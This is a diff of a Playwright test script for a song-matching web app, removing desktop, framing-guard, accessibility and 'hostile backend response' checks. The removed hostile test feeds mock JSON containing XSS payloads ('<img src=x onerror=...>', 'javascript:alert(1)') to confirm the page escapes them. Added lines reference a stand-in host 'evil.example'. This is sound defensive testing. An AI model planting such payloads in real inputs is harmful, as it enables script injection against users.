-        check('no unexpected page errors', not real_errors, real_errors)
-        check('no CSP violations in normal use', page.evaluate('window.__csp.length') == 0, page.evaluate('window.__csp'))
-        check('no horizontal overflow (mobile)', page.evaluate('document.documentElement.scrollWidth <= window.innerWidth'))
-
-        # ---------- desktop layout ----------
-        mock('/__clock?add=70000')
-        dctx = b.new_context(viewport={'width': 1280, 'height': 900}, device_scale_factor=1, locale='en-IN')
-        dctx.route(WEB + '/config.js', lambda r: r.fulfill(status=200, content_type='text/javascript', body=TEST_CFG))
-        dctx.route('https://script.google.com/macros/s/TESTDEPLOY/exec', api_route)
-        dctx.route('https://itunes.apple.com/**', itunes)
-        dctx.route('https://**.mzstatic.com/**', lambda r: r.fulfill(status=200, content_type='image/svg+xml', body=SVG))
-        d = dctx.new_page(); d.goto(WEB + '/index.html')
-        check('desktop: empty state visible beside form', d.locator('#empty').is_visible())
-        for t, e in [('blind', 'Blinding'), ('starboy', 'Starboy'), ('levit', 'Levitating')]: add_song(d, t, e)
-        d.fill('#name', 'desk'); d.click('#go'); d.wait_for_selector('#results .tw')
-        bb1, bb2 = d.locator('.panel').first.bounding_box(), d.locator('#results .hero').bounding_box()
-        check('desktop: two columns', bb2['x'] > bb1['x'] + bb1['width'] - 5, (bb1, bb2))
-        check('no horizontal overflow (desktop)', d.evaluate('document.documentElement.scrollWidth <= window.innerWidth'))
-        d.screenshot(path=OUT + 'results-desktop.png')
-        dctx.close()
-
-        # ---------- hostile backend response ----------
-        hctx = b.new_context(viewport={'width': 390, 'height': 844}, locale='en-IN')
-        hctx.add_init_script("window.__csp=[];document.addEventListener('securitypolicyviolation',e=>window.__csp.push(e.violatedDirective));")
-        hctx.route(WEB + '/config.js', lambda r: r.fulfill(status=200, content_type='text/javascript', body=TEST_CFG))
-        hctx.route('https://itunes.apple.com/**', itunes)
-        hctx.route('https://**.mzstatic.com/**', lambda r: r.fulfill(status=200, content_type='image/svg+xml', body=SVG))
-        evil = {"ok": True, "total": 999999, "twins": [
-            {"n": "<img src=x onerror=__xss=1>", "c": "IN", "l": 1, "t": 1, "m": [[0, 1]], "p": 50},
-            {"n": "javascript:alert(1)", "c": "IN", "l": 1, "t": 1, "m": [[0, 1]], "p": 999},
-            {"n": "ok.name", "c": "ZZ", "l": 1, "t": "x", "m": [[0, 1], [7, 9], ["a", 1]], "p": "high"},
-            {"n": "nomatch", "c": "IN", "l": 0, "t": 1, "m": [], "p": 10}, "garbage", None, 5,
-            {"n": "x" * 500, "c": "IN", "l": 0, "t": 1, "m": [[0, 1]], "p": 1}]}
-        def evil_route(route):
-            body = json.loads(route.request.post_data or '{}')
-            out = {"ok": True} if body.get('a') == 'save' else evil
-            route.fulfill(status=200, content_type='application/json', headers={'access-control-allow-origin': '*'}, body=json.dumps(out))
-        hctx.route('https://script.google.com/macros/s/TESTDEPLOY/exec', evil_route)
-        h = hctx.new_page(); h.goto(WEB + '/index.html')
-        add_song(h, 'blind', 'Blinding'); add_song(h, 'starboy', 'Starboy'); h.fill('#name', 'victim'); h.click('#go'); h.wait_for_selector('#results .tw')
-        check('hostile: 3 sane rows survive', twins(h) == ['img src=x onerror=__xss=1', 'javascript:alert(1)', 'ok.name'], twins(h))
-        check('hostile: no script ran, no javascript: links', h.evaluate('window.__xss') is None and h.locator('a[href^="javascript"]').count() == 0)
-        check('hostile: only the valid id is linked', h.locator('#results a').count() == 1 and h.get_attribute('#results a', 'href') == 'https://open.spotify.com/user/ok.name')
-        check('hostile: percent clamped to 0..100', h.locator('#results .tw .pct').all_inner_texts() == ['50%', '100%', '0%'], h.locator('#results .tw .pct').all_inner_texts())
-        hctx.close()
-
-        # ---------- framing guard ----------
-        fp = ctx.new_page(); fp.set_content('<iframe id=f src="%s/index.html" width=400 height=300></iframe>' % WEB)
-        fr = fp.frame_locator('#f'); fp.wait_for_timeout(800)
-        check('framed copy refuses to run', 'own tab' in fr.locator('a').inner_text() and fr.locator('form').count() == 0)
-        fp.close()
-
-        # ---------- unconfigured page ----------
-        uctx = b.new_context(viewport={'width': 390, 'height': 844})
-        up = uctx.new_page(); up.goto(WEB + '/index.html')
-        check('unconfigured: setup banner shown', up.locator('#setup').is_visible())
-        add_song_up = up.fill('#song', 'x')
-        up.fill('#name', 'tester'); up.select_option('#cc', 'IN')
-        uctx.close()
-
-        # ---------- a11y quick look + contrast ----------
-        snap = page.locator('body').aria_snapshot()
-        check('a11y: landmarks + labelled controls', all(w in snap for w in ['main', 'banner', 'contentinfo', 'combobox', 'radio', 'heading']), snap[:400])
-        def lum(h):
-            c = [int(h[i:i+2], 16) / 255 for i in (1, 3, 5)]
-            c = [x / 12.92 if x <= .03928 else ((x + .055) / 1.055) ** 2.4 for x in c]; return .2126 * c[0] + .7152 * c[1] + .0722 * c[2]
-        def ratio(a, b): la, lb = sorted([lum(a), lum(b)], reverse=True); return (la + .05) / (lb + .05)
-        for fg, bg, name in [('#9a9a9a', '#0b0b0b', 'dim'), ('#7c7c7c', '#0b0b0b', 'faint'), ('#1ed760', '#000000', 'accent'), ('#000000', '#1ed760', 'btn'), ('#ff8a8a', '#000000', 'error'), ('#f1d98a', '#1a1505', 'banner')]:
-            check('contrast >= 4.5 (%s)' % name, ratio(fg, bg) >= 4.5, round(ratio(fg, bg), 2))
-        b.close()
-finally:
-    for pr in procs: pr.terminate()
-
-print('\nFAILED:' if fails else '\nALL PASSED', fails or '')
-sys.exit(1 if fails else 0)
+    real = [e for e in errors if 'Failed to load resource' not in e and 'evil.example' not in e and 'Content Security Policy' not in e and 'net::' not in e]
+    check('no unexpected page errors', not real, real)
+    check('no CSP violations after the reload either', page.evaluate('window.__csp.length') == 0, page.evaluate('window.__csp'))
+    b.close()
+print('screenshots:', OUT)
+finish()
